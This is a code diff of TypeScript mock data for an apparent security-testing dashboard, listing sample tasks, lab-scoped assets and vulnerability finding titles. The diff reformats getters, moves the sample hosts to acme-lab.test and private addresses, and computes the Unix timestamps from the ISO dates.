@@ -10,6 +10,7 @@ import type {
   Agent,
   AgentDetail,
   Asset,
+  AssetInterceptRule,
   Audit,
   Company,
   Conversation,
@@ -37,6 +38,8 @@ import type {
   Stats,
   Task,
   TaskCategory,
+  TaskConstraint,
+  TaskGoal,
   TaskNode,
   TaskTemplate,
   TokenTotal,
@@ -56,21 +59,30 @@ export const tasks: Task[] = [
   {
     id: "t-acme-web",
     category_id: 1,
-    get category_name() { return swt("interface.m2431"); },
-    set category_name(value: string) { Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true }); },
-    get description() { return swt("interface.m2432"); },
-    set description(value: string) { Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true }); },
-    get goal() { return swt("interface.m2433"); },
-    set goal(value: string) { Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true }); },
+    get category_name() {
+      return swt("interface.m2431");
+    },
+    set category_name(value: string) {
+      Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get description() {
+      return swt("interface.m2432");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get goal() {
+      return swt("interface.m2433");
+    },
+    set goal(value: string) {
+      Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true });
+    },
     status: "running",
     created_at: T("2026-07-24T09:12:00Z"),
-    created_unix: 1785489120,
     last_activity: T("2026-07-26T03:58:22Z"),
-    last_activity_unix: 1785643102,
     paused: false,
     active: true,
     in_flight: 3,
-    findings: { critical: 1, high: 2, medium: 1, low: 0 },
     stalled: false,
     goals_total: 5,
     goals_met: 2,
@@ -85,21 +97,30 @@ export const tasks: Task[] = [
   {
     id: "t-acme-api",
     category_id: 2,
-    get category_name() { return swt("interface.m2434"); },
-    set category_name(value: string) { Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true }); },
-    get description() { return swt("interface.m2435"); },
-    set description(value: string) { Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true }); },
-    get goal() { return swt("interface.m2436"); },
-    set goal(value: string) { Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true }); },
+    get category_name() {
+      return swt("interface.m2434");
+    },
+    set category_name(value: string) {
+      Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get description() {
+      return swt("interface.m2435");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get goal() {
+      return swt("interface.m2436");
+    },
+    set goal(value: string) {
+      Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true });
+    },
     status: "running",
     created_at: T("2026-07-25T14:05:00Z"),
-    created_unix: 1785592500,
     last_activity: T("2026-07-26T03:40:10Z"),
-    last_activity_unix: 1785642010,
     paused: false,
     active: false,
     in_flight: 2,
-    findings: { critical: 0, high: 1, medium: 1, low: 0 },
     stalled: false,
     goals_total: 4,
     goals_met: 1,
@@ -114,17 +135,27 @@ export const tasks: Task[] = [
   {
     id: "t-shop-pay",
     category_id: 2,
-    get category_name() { return swt("interface.m2434"); },
-    set category_name(value: string) { Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true }); },
-    get description() { return swt("interface.m2437"); },
-    set description(value: string) { Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true }); },
-    get goal() { return swt("interface.m2438"); },
-    set goal(value: string) { Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true }); },
+    get category_name() {
+      return swt("interface.m2434");
+    },
+    set category_name(value: string) {
+      Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get description() {
+      return swt("interface.m2437");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get goal() {
+      return swt("interface.m2438");
+    },
+    set goal(value: string) {
+      Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true });
+    },
     status: "paused",
     created_at: T("2026-07-22T08:30:00Z"),
-    created_unix: 1785313800,
     last_activity: T("2026-07-23T18:40:10Z"),
-    last_activity_unix: 1785436810,
     paused: true,
     active: false,
     in_flight: 0,
@@ -142,19 +173,28 @@ export const tasks: Task[] = [
   {
     id: "t-vpn-edge",
     category_id: 1,
-    get category_name() { return swt("interface.m2431"); },
-    set category_name(value: string) { Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true }); },
-    get description() { return swt("interface.m2439"); },
-    set description(value: string) { Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true }); },
-    get goal() { return swt("interface.m2440"); },
-    set goal(value: string) { Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true }); },
+    get category_name() {
+      return swt("interface.m2431");
+    },
+    set category_name(value: string) {
+      Object.defineProperty(this, "category_name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get description() {
+      return swt("interface.m2439");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get goal() {
+      return swt("interface.m2440");
+    },
+    set goal(value: string) {
+      Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true });
+    },
     status: "done",
     created_at: T("2026-07-18T08:00:00Z"),
-    created_unix: 1784966400,
     completed_at: T("2026-07-20T22:11:00Z"),
-    completed_unix: 1785190260,
     last_activity: T("2026-07-20T22:11:00Z"),
-    last_activity_unix: 1785190260,
     paused: false,
     active: false,
     in_flight: 0,
@@ -171,19 +211,36 @@ export const tasks: Task[] = [
   },
 ];
 
+// Epoch fields repeat the ISO times above. Deriving them keeps the task list, the
+// findings and the approval records on one clock.
+const unix = (iso?: string) => (iso ? Date.parse(iso) / 1000 : undefined);
+for (const task of tasks) {
+  task.created_unix = unix(task.created_at);
+  task.completed_unix = unix(task.completed_at);
+  task.last_activity_unix = unix(task.last_activity);
+}
+
 export const taskCategories: TaskCategory[] = [
   {
     id: 1,
-    get name() { return swt("interface.m2431"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
+    get name() {
+      return swt("interface.m2431");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_count: 2,
     created_at: T("2026-07-18T08:00:00Z"),
     updated_at: T("2026-07-25T08:00:00Z"),
   },
   {
     id: 2,
-    get name() { return swt("interface.m2434"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
+    get name() {
+      return swt("interface.m2434");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_count: 2,
     created_at: T("2026-07-19T08:00:00Z"),
     updated_at: T("2026-07-24T08:00:00Z"),
@@ -193,23 +250,47 @@ export const taskCategories: TaskCategory[] = [
 export const taskTemplates: TaskTemplate[] = [
   {
     id: 1,
-    get name() { return swt("interface.m2441"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
-    get description() { return swt("interface.m2442"); },
-    set description(value: string) { Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true }); },
-    get goal() { return swt("interface.m2443"); },
-    set goal(value: string) { Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true }); },
+    get name() {
+      return swt("interface.m2441");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get description() {
+      return swt("interface.m2442");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get goal() {
+      return swt("interface.m2443");
+    },
+    set goal(value: string) {
+      Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true });
+    },
     created_at: T("2026-07-20T08:00:00Z"),
     updated_at: T("2026-07-25T08:00:00Z"),
   },
   {
     id: 2,
-    get name() { return swt("interface.m2444"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
-    get description() { return swt("interface.m2445"); },
-    set description(value: string) { Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true }); },
-    get goal() { return swt("interface.m2446"); },
-    set goal(value: string) { Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true }); },
+    get name() {
+      return swt("interface.m2444");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get description() {
+      return swt("interface.m2445");
+    },
+    set description(value: string) {
+      Object.defineProperty(this, "description", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get goal() {
+      return swt("interface.m2446");
+    },
+    set goal(value: string) {
+      Object.defineProperty(this, "goal", { value, writable: true, enumerable: true, configurable: true });
+    },
     created_at: T("2026-07-19T08:00:00Z"),
     updated_at: T("2026-07-24T08:00:00Z"),
   },
@@ -263,14 +344,25 @@ export function stats(
 export const companies: Company[] = [
   {
     id: 1,
-    name: "Acme Corp",
+    name: "Acme Lab",
     logo: "",
     asset_count: 18,
     scope: [
-      { id: 1, company_id: 1, kind: "domain", domain: "acme.com", raw: "acme.com", get reason() { return swt("interface.m2447"); },
-    set reason(value: string) { Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true }); } },
-      { id: 2, company_id: 1, kind: "cidr", net: "203.0.113.0/24", raw: "203.0.113.0/24" },
-      { id: 3, company_id: 1, kind: "ip", net: "198.51.100.20", raw: "198.51.100.20" },
+      {
+        id: 1,
+        company_id: 1,
+        kind: "domain",
+        domain: "acme-lab.test",
+        raw: "acme-lab.test",
+        get reason() {
+          return swt("interface.m2447");
+        },
+        set reason(value: string) {
+          Object.defineProperty(this, "reason", { value, writable: true, enumerable: true, configurable: true });
+        },
+      },
+      { id: 2, company_id: 1, kind: "cidr", net: "10.20.0.0/24", raw: "10.20.0.0/24" },
+      { id: 3, company_id: 1, kind: "ip", net: "10.20.1.20", raw: "10.20.1.20" },
     ],
   },
 ];
@@ -281,12 +373,16 @@ export const assets: Asset[] = [
     type: "root_domain",
     company_id: 1,
     task_ids: [1],
-    domain: "acme.com",
-    root_domain: "acme.com",
-    get icp() { return swt("interface.m2448"); },
-    set icp(value: string) { Object.defineProperty(this, "icp", { value, writable: true, enumerable: true, configurable: true }); },
+    domain: "acme-lab.test",
+    root_domain: "acme-lab.test",
+    get icp() {
+      return swt("interface.m2448");
+    },
+    set icp(value: string) {
+      Object.defineProperty(this, "icp", { value, writable: true, enumerable: true, configurable: true });
+    },
     record_type: "A",
-    record_value: ["203.0.113.10"],
+    record_value: ["10.20.0.10"],
     last_seen: T("2026-07-26T02:00:00Z"),
   },
   {
@@ -294,10 +390,10 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [1],
-    domain: "www.acme.com",
-    root_domain: "acme.com",
+    domain: "www.acme-lab.test",
+    root_domain: "acme-lab.test",
     record_type: "CNAME",
-    record_value: "acme.com",
+    record_value: "acme-lab.test",
     last_seen: T("2026-07-26T02:01:00Z"),
   },
   {
@@ -305,10 +401,10 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [2],
-    domain: "api.acme.com",
-    root_domain: "acme.com",
+    domain: "api.acme-lab.test",
+    root_domain: "acme-lab.test",
     record_type: "A",
-    record_value: ["203.0.113.11"],
+    record_value: ["10.20.0.11"],
     last_seen: T("2026-07-26T02:02:00Z"),
   },
   {
@@ -316,10 +412,10 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [3],
-    domain: "shop.acme.com",
-    root_domain: "acme.com",
+    domain: "shop.acme-lab.test",
+    root_domain: "acme-lab.test",
     record_type: "A",
-    record_value: ["203.0.113.12"],
+    record_value: ["10.20.0.12"],
     last_seen: T("2026-07-26T02:03:00Z"),
   },
   {
@@ -327,10 +423,10 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [4],
-    domain: "vpn.acme.com",
-    root_domain: "acme.com",
+    domain: "vpn.acme-lab.test",
+    root_domain: "acme-lab.test",
     record_type: "A",
-    record_value: ["198.51.100.20"],
+    record_value: ["10.20.1.20"],
     last_seen: T("2026-07-20T02:00:00Z"),
   },
   {
@@ -338,10 +434,10 @@ export const assets: Asset[] = [
     type: "subdomain",
     company_id: 1,
     task_ids: [1],
-    domain: "admin.acme.com",
-    root_domain: "acme.com",
+    domain: "admin.acme-lab.test",
+    root_domain: "acme-lab.test",
     record_type: "A",
-    record_value: ["203.0.113.10"],
+    record_value: ["10.20.0.10"],
     last_seen: T("2026-07-26T02:04:00Z"),
   },
   {
@@ -349,8 +445,8 @@ export const assets: Asset[] = [
     type: "ip",
     company_id: 1,
     task_ids: [1, 2],
-    ip: "203.0.113.10",
-    c_segment: "203.0.113.0",
+    ip: "10.20.0.10",
+    c_segment: "10.20.0.0",
     open_ports: [
       { port: 80, service: "http" },
       { port: 443, service: "https" },
@@ -363,8 +459,8 @@ export const assets: Asset[] = [
     type: "ip",
     company_id: 1,
     task_ids: [2],
-    ip: "203.0.113.11",
-    c_segment: "203.0.113.0",
+    ip: "10.20.0.11",
+    c_segment: "10.20.0.0",
     open_ports: [{ port: 443, service: "https" }],
     last_seen: T("2026-07-26T02:06:00Z"),
   },
@@ -373,8 +469,8 @@ export const assets: Asset[] = [
     type: "ip",
     company_id: 1,
     task_ids: [4],
-    ip: "198.51.100.20",
-    c_segment: "198.51.100.0",
+    ip: "10.20.1.20",
+    c_segment: "10.20.1.0",
     open_ports: [
       { port: 443, service: "https" },
       { port: 500, service: " isakmp" },
@@ -386,7 +482,7 @@ export const assets: Asset[] = [
     type: "service",
     company_id: 1,
     task_ids: [1],
-    ip: "203.0.113.10",
+    ip: "10.20.0.10",
     port: 443,
     service_type: "https",
     service_name: "nginx/1.24.0",
@@ -397,7 +493,7 @@ export const assets: Asset[] = [
     type: "service",
     company_id: 1,
     task_ids: [4],
-    ip: "198.51.100.20",
+    ip: "10.20.1.20",
     port: 22,
     service_type: "ssh",
     service_name: "OpenSSH 8.9p1",
@@ -408,14 +504,22 @@ export const assets: Asset[] = [
     type: "app",
     company_id: 1,
     task_ids: [1],
-    url: "https://www.acme.com",
-    get app_name() { return swt("interface.m2449"); },
-    set app_name(value: string) { Object.defineProperty(this, "app_name", { value, writable: true, enumerable: true, configurable: true }); },
+    url: "https://www.acme-lab.test",
+    get app_name() {
+      return swt("interface.m2449");
+    },
+    set app_name(value: string) {
+      Object.defineProperty(this, "app_name", { value, writable: true, enumerable: true, configurable: true });
+    },
     category: "corp",
     status_code: 200,
     content_length: 48213,
-    get page_title() { return swt("interface.m2450"); },
-    set page_title(value: string) { Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true }); },
+    get page_title() {
+      return swt("interface.m2450");
+    },
+    set page_title(value: string) {
+      Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true });
+    },
     technologies: ["Nginx", "React", "Cloudflare"],
     favicon_mmh3: "-1580860059",
     last_seen: T("2026-07-26T02:08:00Z"),
@@ -425,14 +529,22 @@ export const assets: Asset[] = [
     type: "app",
     company_id: 1,
     task_ids: [1],
-    url: "https://admin.acme.com",
-    get app_name() { return swt("interface.m2451"); },
-    set app_name(value: string) { Object.defineProperty(this, "app_name", { value, writable: true, enumerable: true, configurable: true }); },
+    url: "https://admin.acme-lab.test",
+    get app_name() {
+      return swt("interface.m2451");
+    },
+    set app_name(value: string) {
+      Object.defineProperty(this, "app_name", { value, writable: true, enumerable: true, configurable: true });
+    },
     category: "admin",
     status_code: 200,
     content_length: 12044,
-    get page_title() { return swt("interface.m2452"); },
-    set page_title(value: string) { Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true }); },
+    get page_title() {
+      return swt("interface.m2452");
+    },
+    set page_title(value: string) {
+      Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true });
+    },
     technologies: ["Nginx", "Vue", "Element-UI"],
     last_seen: T("2026-07-26T02:09:00Z"),
   },
@@ -441,7 +553,7 @@ export const assets: Asset[] = [
     type: "app",
     company_id: 1,
     task_ids: [2],
-    url: "https://api.acme.com",
+    url: "https://api.acme-lab.test",
     app_name: "REST API",
     category: "api",
     status_code: 401,
@@ -455,7 +567,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [2],
-    url: "https://api.acme.com/v1/orders",
+    url: "https://api.acme-lab.test/v1/orders",
     method: "GET",
     status_code: 200,
     params: [
@@ -469,7 +581,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [2],
-    url: "https://api.acme.com/v1/users/me",
+    url: "https://api.acme-lab.test/v1/users/me",
     method: "GET",
     status_code: 200,
     last_seen: T("2026-07-26T02:12:00Z"),
@@ -479,7 +591,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [1],
-    url: "https://admin.acme.com/login",
+    url: "https://admin.acme-lab.test/login",
     method: "POST",
     status_code: 200,
     params: [{ name: "username" }, { name: "password" }],
@@ -490,7 +602,7 @@ export const assets: Asset[] = [
     type: "endpoint",
     company_id: 1,
     task_ids: [1],
-    url: "https://www.acme.com/search",
+    url: "https://www.acme-lab.test/search",
     method: "GET",
     status_code: 200,
     params: [{ name: "q", in: "query" }],
@@ -572,8 +684,12 @@ export const assets: Asset[] = [
     company_id: 1,
     task_ids: [1],
     url: "http://10.10.10.20:8080",
-    get app_name() { return swt("interface.m2453"); },
-    set app_name(value: string) { Object.defineProperty(this, "app_name", { value, writable: true, enumerable: true, configurable: true }); },
+    get app_name() {
+      return swt("interface.m2453");
+    },
+    set app_name(value: string) {
+      Object.defineProperty(this, "app_name", { value, writable: true, enumerable: true, configurable: true });
+    },
     category: "ci",
     status_code: 200,
     content_length: 14200,
@@ -592,6 +708,8 @@ export const assets: Asset[] = [
     last_seen: T("2026-07-25T21:35:00Z"),
   },
 ];
+
+companies[0].asset_count = assets.length;
 
 export const assetCounts: Record<string, number> = assets.reduce<Record<string, number>>((m, a) => {
   m[a.type] = (m[a.type] ?? 0) + 1;
@@ -617,20 +735,40 @@ export const findings: Finding[] = [
     id: "f-1",
     assets: [assetRef(18)],
     vulnclass: "SQL Injection",
-    get name() { return swt("interface.m2454"); },
-    set name(value: string) { Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true }); },
+    get name() {
+      return swt("interface.m2454");
+    },
+    set name(value: string) {
+      Object.defineProperty(this, "name", { value, writable: true, enumerable: true, configurable: true });
+    },
     severity: "high",
     status: "pending",
-    get report() { return swt("interface.m2455"); },
-    set report(value: string) { Object.defineProperty(this, "report", { value, writable: true, enumerable: true, configurable: true }); },
-    get summary() { return swt("interface.m2456"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2457"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get report() {
+      return swt("interface.m2455");
+    },
+    set report(value: string) {
+      Object.defineProperty(this, "report", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get summary() {
+      return swt("interface.m2456");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2457");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i-2",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-26T01:20:00Z"),
   },
   {
@@ -639,14 +777,26 @@ export const findings: Finding[] = [
     vulnclass: "IDOR",
     severity: "high",
     status: "pending",
-    get summary() { return swt("interface.m2459"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2460"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2459");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2460");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i-5",
     task_id: "t-acme-api",
-    get task_description() { return swt("interface.m2435"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2435");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-26T02:44:00Z"),
   },
   {
@@ -655,13 +805,25 @@ export const findings: Finding[] = [
     vulnclass: "Weak JWT",
     severity: "high",
     status: "pending",
-    get summary() { return swt("interface.m2461"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2462"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2461");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2462");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_id: "t-acme-api",
-    get task_description() { return swt("interface.m2435"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2435");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-26T03:02:00Z"),
   },
   {
@@ -670,13 +832,25 @@ export const findings: Finding[] = [
     vulnclass: "Reflected XSS",
     severity: "medium",
     status: "pending",
-    get summary() { return swt("interface.m2463"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2464"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2463");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2464");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T22:10:00Z"),
   },
   {
@@ -685,13 +859,25 @@ export const findings: Finding[] = [
     vulnclass: "Exposed .git",
     severity: "medium",
     status: "pending",
-    get summary() { return swt("interface.m2465"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2466"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2465");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2466");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T20:30:00Z"),
   },
   {
@@ -700,14 +886,26 @@ export const findings: Finding[] = [
     vulnclass: "Default Credentials",
     severity: "high",
     status: "pending",
-    get summary() { return swt("interface.m2467"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2468"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2467");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2468");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     intent_id: "i-3",
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-26T03:50:00Z"),
   },
   {
@@ -716,13 +914,25 @@ export const findings: Finding[] = [
     vulnclass: "Open Redirect",
     severity: "low",
     status: "pending",
-    get summary() { return swt("interface.m2469"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2470"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2469");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2470");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T19:12:00Z"),
   },
   {
@@ -731,13 +941,25 @@ export const findings: Finding[] = [
     vulnclass: "Missing Rate Limit",
     severity: "medium",
     status: "pending",
-    get summary() { return swt("interface.m2471"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2472"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2471");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2472");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_id: "t-acme-web",
-    get task_description() { return swt("interface.m2458"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2458");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T18:40:00Z"),
   },
   {
@@ -746,13 +968,25 @@ export const findings: Finding[] = [
     vulnclass: "Verbose Error",
     severity: "low",
     status: "pending",
-    get summary() { return swt("interface.m2473"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2474"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2473");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2474");
+    },
+    set evidence(value: string) {
+      Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true });
+    },
     task_id: "t-acme-api",
-    get task_description() { return swt("interface.m2435"); },
-    set task_description(value: string) { Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true }); },
+    get task_description() {
+      return swt("interface.m2435");
+    },
+    set task_description(value: string) {
+      Object.defineProperty(this, "task_description", { value, writable: true, enumerable: true, configurable: true });
+    },
     ts: T("2026-07-25T23:05:00Z"),
   },
   {
@@ -761,13 +995,25 @@ export const findings: Finding[] = [
     vulnclass: "Outdated Component",
     severity: "medium",
     status: "pending",
-    get summary() { return swt("interface.m2475"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
-    get evidence() { return swt("interface.m2476"); },
-    set evidence(value: string) { Object.defineProperty(this, "evidence", { value, writable: true, enumerable: true, configurable: true }); },
+    get summary() {
+      return swt("interface.m2475");
+    },
+    set summary(value: string) {
+      Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+    },
+    get evidence() {
+      return swt("interface.m2476");
+    },
